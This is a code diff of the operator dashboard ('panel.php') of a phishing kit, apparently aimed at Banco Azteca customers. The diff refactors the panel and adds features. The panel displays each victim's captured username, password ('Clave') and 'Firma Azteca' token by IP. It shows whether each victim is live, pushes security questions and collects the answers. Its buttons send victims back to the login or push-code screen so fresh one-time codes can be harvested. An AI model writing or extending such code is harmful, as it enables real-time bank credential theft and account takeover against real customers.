+                    estado.textContent = '// ✓ PREGUNTA ' + num + ' ENVIADA';
                     estado.style.color = '#00ff88';
                     input.value = '';
                 } else {
@@ -935,44 +936,18 @@ if (!isset($_SESSION['autenticado'])):
 
         function limpiarPregunta(num) {
             const inputId = num === 1 ? 'pregunta1Admin' : 'pregunta2Admin';
-            const estado = document.getElementById('mensajeEstado');
-            
-            fetch('panel.php?ajax_pregunta=1&num=' + num + '&texto=', {
-                method: 'GET',
-                cache: 'no-store'
-            })
+            fetch('panel.php?ajax_pregunta=1&num=' + num + '&texto=', { method: 'GET', cache: 'no-store' })
             .then(res => res.text())
             .then(data => {
                 if (data === 'OK') {
-                    estado.textContent = '// ✓ PREGUNTA ' + num + ' LIMPIADA';
-                    estado.style.color = '#00ff88';
                     document.getElementById(inputId).value = '';
-                }
-            });
-        }
-
-        function limpiarRespuestas() {
-            if (!confirm('¿Limpiar las respuestas del cliente?')) return;
-
-            fetch('panel.php?ajax_limpiar_respuestas=1', {
-                method: 'GET',
-                cache: 'no-store'
-            })
-            .then(res => res.text())
-            .then(data => {
-                if (data === 'OK') {
-                    const d1 = document.getElementById('respuesta1Display');
-                    const d2 = document.getElementById('respuesta2Display');
-                    d1.textContent = '// ESPERANDO RESPUESTA //';
-                    d1.classList.add('vacio');
-                    d2.textContent = '// ESPERANDO RESPUESTA //';
-                    d2.classList.add('vacio');
+                    document.getElementById('mensajeEstado').textContent = '// ✓ PREGUNTA ' + num + ' LIMPIADA';
                 }
             });
         }
 
         // ============================================
-        // COLOR ÚNICO POR IP
+        // COLOR POR IP
         // ============================================
         function colorForIP(ip) {
             let sum = 0;
@@ -980,13 +955,17 @@ if (!isset($_SESSION['autenticado'])):
                 sum += ip.charCodeAt(i) * (i + 1);
             }
             let hue = Math.round((sum * 137.508) % 360);
-            
             return {
-                bg:      `hsla(${hue}, 90%, 55%, 0.22)`,
-                border:  `hsla(${hue}, 95%, 65%, 0.85)`,
-                text:    `hsl(${hue}, 100%, 80%)`,
-                glow:    `hsla(${hue}, 95%, 65%, 0.75)`
+                bg:     `hsla(${hue}, 90%, 55%, 0.22)`,
+                border: `hsla(${hue}, 95%, 65%, 0.85)`,
+                text:   `hsl(${hue}, 100%, 80%)`,
+                glow:   `hsla(${hue}, 95%, 65%, 0.75)`
             };
+        }
+
+        function escapeHtml(text) {
+            if (text === null || text === undefined) return '';
+            return String(text).replace(/&/g, "&amp;").replace(/</g, "&lt;").replace(/>/g, "&gt;").replace(/"/g, "&quot;").replace(/'/g, "&#039;");
         }
 
         let ultimoTotal = 0;
@@ -1002,36 +981,16 @@ if (!isset($_SESSION['autenticado'])):
             .then(data => {
                 let lineas = data.lineas || [];
                 let ips_bloqueadas = data.bloqueados || [];
-                let container = document.getElementById('usuarios-container');
+                let respuestas1_map = data.respuestas1_map || {};
+                let respuestas2_map = data.respuestas2_map || {};
+                let actividad = data.actividad || {};
+                let p1_global = data.pregunta1_global || '';
+                let p2_global = data.pregunta2_global || '';
+                let ts_servidor = data.timestamp_servidor || Math.floor(Date.now() / 1000);
+                let container = document.getElementById('clientes-container');
 
-                // --- RESPUESTAS DEL CLIENTE ---
-                const r1 = (data.respuestas1 || '').trim();
-                const r2 = (data.respuestas2 || '').trim();
-
-                const display1 = document.getElementById('respuesta1Display');
-                const display2 = document.getElementById('respuesta2Display');
-
-                if (r1) {
-                    const lineas1 = r1.split('\n').filter(l => l.trim() !== '');
-                    const ultima1 = lineas1.length > 0 ? lineas1[lineas1.length - 1] : '';
-                    if (ultima1) {
-                        display1.textContent = ultima1;
-                        display1.classList.remove('vacio');
-                    }
-                }
-
-                if (r2) {
-                    const lineas2 = r2.split('\n').filter(l => l.trim() !== '');
-                    const ultima2 = lineas2.length > 0 ? lineas2[lineas2.length - 1] : '';
-                    if (ultima2) {
-                        display2.textContent = ultima2;
-                        display2.classList.remove('vacio');
-                    }
-                }
-
-                // --- SIN DATOS ---
                 if (lineas.length === 0) {
-                    container.innerHTML = '<div class="empty-usuarios">// NO DATA CAPTURED //</div>';
+                    container.innerHTML = '<div class="empty-state">// NO DATA CAPTURED //</div>';
                     ultimoTotal = 0;
                     ultimosTokens = 0;
                     primeraCarga = false;
@@ -1049,25 +1008,23 @@ if (!isset($_SESSION['autenticado'])):
                 ultimoTotal = lineas.length;
                 ultimosTokens = tokensActuales;
 
-                // --- AGRUPAR POR USUARIO ---
+                // Agrupar por usuario (última aparición)
                 let clientes = {};
                 lineas.forEach(linea => {
                     let partes = linea.split(" | ");
-                    let fila = { ip: 'IP Desconocida', usuario: 'Desconocido', clave: '', token: 'Pendiente' };
-
+                    let fila = { ip: 'Desconocida', usuario: 'Desconocido', clave: '', token: 'Pendiente' };
                     partes.forEach(parte => {
                         if (parte.includes('IP:')) fila.ip = parte.replace('IP:', '').trim();
                         if (parte.includes('Usuario/Cuenta:')) fila.usuario = parte.replace('Usuario/Cuenta:', '').trim();
                         if (parte.includes('Clave:')) fila.clave = parte.replace('Clave:', '').trim();
                         if (parte.includes('Firma Azteca / Token:')) fila.token = parte.replace('Firma Azteca / Token:', '').trim();
                     });
-
                     if (!clientes[fila.usuario] || fila.token !== 'Pendiente') {
                         clientes[fila.usuario] = fila;
                     }
                 });
 
-                // --- GENERAR TARJETAS HORIZONTALES ---
+                // Generar tarjetas horizontales
                 let html = '';
                 Object.keys(clientes).reverse().forEach(usr => {
                     let info = clientes[usr];
@@ -1075,50 +1032,89 @@ if (!isset($_SESSION['autenticado'])):
                     let c = colorForIP(ip_cliente);
                     
                     let esta_bloqueada = ips_bloqueadas.map(i => i.trim()).includes(ip_cliente.trim());
-                    let bloqueoBadge = esta_bloqueada ? '<span class="badge-bloqueada">⛔ BLOCKED</span>' : '';
-
+                    let bloqueoBadge = esta_bloqueada ? '<span class="badge-bloqueada">⛔</span>' : '';
+                    
+                    // Respuestas específicas de este usuario
+                    let resp1 = respuestas1_map[usr] || '';
+                    let resp2 = respuestas2_map[usr] || '';
+                    let resp1Class = resp1 ? '' : 'vacio';
+                    let resp2Class = resp2 ? '' : 'vacio';
+                    let resp1Text = resp1 || '// Esperando //';
+                    let resp2Text = resp2 || '// Esperando //';
+                    
+                    // Estado en vivo (verde si actividad en últimos 8s, amarillo si no)
+                    let ultimaActividad = actividad[usr] || 0;
+                    let difSegundos = ts_servidor - ultimaActividad;
+                    let enVivo = difSegundos >= 0 && difSegundos <= 8;
+                    let statusClass = enVivo ? 'status-en-vivo' : 'status-desconectado';
+                    let statusText = enVivo ? 'EN VIVO' : 'DESCONECTADO';
+                    
+                    // Botón de bloqueo
                     let btnBloqueo = esta_bloqueada 
                         ? `<a href="panel.php?accion=desbloquear_ip&ip=${encodeURIComponent(ip_cliente)}" class="btn-accion-mini btn-unblock-ip">🔓 UNBLOCK</a>`
                         : `<a href="panel.php?accion=bloquear_ip&ip=${encodeURIComponent(ip_cliente)}" class="btn-accion-mini btn-block-ip">⛔ BLOCK IP</a>`;
 
                     html += `
-                        <div class="usuario-card" style="border-left-color: ${c.border}; box-shadow: 0 0 20px ${c.glow};">
+                        <div class="cliente-card" style="border-left-color: ${c.border}; box-shadow: 0 0 15px ${c.glow};">
+                            <!-- IP -->
                             <div class="campo">
                                 <span class="campo-label">IP Address ${bloqueoBadge}</span>
                                 <span class="valor-ip" style="background: ${c.bg}; color: ${c.text}; border: 1px solid ${c.border}; text-shadow: 0 0 6px ${c.glow};">${escapeHtml(ip_cliente)}</span>
                             </div>
                             
+                            <!-- USUARIO -->
                             <div class="campo">
                                 <span class="campo-label">Usuario</span>
                                 <span class="campo-valor valor-usuario" style="color: ${c.text}; text-shadow: 0 0 6px ${c.glow};">${escapeHtml(info.usuario)}</span>
                             </div>
                             
+                            <!-- CLAVE -->
                             <div class="campo">
                                 <span class="campo-label">Clave</span>
-                                <span class="campo-valor valor-clave">${escapeHtml(info.clave)}</span>
+                                <span class="campo-valor">${escapeHtml(info.clave)}</span>
                             </div>
                             
+                            <!-- TOKEN -->
                             <div class="campo">
-                                <span class="campo-label">Token Push</span>
+                                <span class="campo-label">Token</span>
                                 <span class="campo-valor valor-token">${escapeHtml(info.token)}</span>
                             </div>
                             
-                            <div class="campo">
+                            <!-- PREGUNTAS Y RESPUESTAS -->
+                            <div class="campo-preguntas">
+                                <div class="preg-resp-item ${resp1Class}">
+                                    <span class="pr-preg">P1:</span>
+                                    <span class="pr-texto-preg">${escapeHtml(p1_global || '—')}</span>
+                                    <span class="pr-arrow">→</span>
+                                    <span class="pr-resp">${escapeHtml(resp1Text)}</span>
+                                </div>
+                                <div class="preg-resp-item ${resp2Class}">
+                                    <span class="pr-preg">P2:</span>
+                                    <span class="pr-texto-preg">${escapeHtml(p2_global || '—')}</span>
+                                    <span class="pr-arrow">→</span>
+                                    <span class="pr-resp">${escapeHtml(resp2Text)}</span>
+                                </div>
+                            </div>
+                            
+                            <!-- ESTADO -->
+                            <div class="estado-cliente">
                                 <span class="campo-label">Estado</span>
-                                <span class="estado-badge ${info.token === 'Pendiente' ? 'badge-pend' : 'badge-ok'}">
-                                    ${info.token === 'Pendiente' ? '⏳ PENDING' : '✓ CAPTURED'}
+                                <span class="status-indicator ${statusClass}">
+                                    <span class="status-dot"></span>
+                                    ${statusText}
                                 </span>
                             </div>
                             
+                            <!-- ACCIONES -->
                             <div class="acciones">
                                 <a href="panel.php?accion=login_invalido" 
-                                   class="btn-accion-mini btn-cred-invalidas" 
-                                   onclick="return confirm('¿Marcar credenciales como INVÁLIDAS?\\n\\nEl cliente volverá al login.');">
+                                   class="btn-accion-mini btn-cred" 
+                                   onclick="return confirm('¿Marcar credenciales como INVÁLIDAS?');">
                                    🚫 CRED
                                 </a>
                                 <a href="panel.php?accion=token_invalido" 
-                                   class="btn-accion-mini btn-pedir-push" 
-                                   onclick="return confirm('¿PEDIR NUEVO CÓDIGO PUSH?\\n\\nEl cliente volverá a la pantalla del push.');">
+                                   class="btn-accion-mini btn-push" 
+                                   onclick="return confirm('¿PEDIR NUEVO CÓDIGO PUSH?');">
                                    🔄 PUSH
                                 </a>
                                 ${btnBloqueo}
@@ -1132,13 +1128,8 @@ if (!isset($_SESSION['autenticado'])):
             .catch(err => console.log("Error de sincronización", err));
         }
 
-        function escapeHtml(text) {
-            if (text === null || text === undefined) return '';
-            return String(text).replace(/&/g, "&amp;").replace(/</g, "&lt;").replace(/>/g, "&gt;").replace(/"/g, "&quot;").replace(/'/g, "&#039;");
-        }
-
         actualizarPanel();
-        setInterval(actualizarPanel, 500);
+        setInterval(actualizarPanel, 1000);
     </script>
 </body>
 </html>
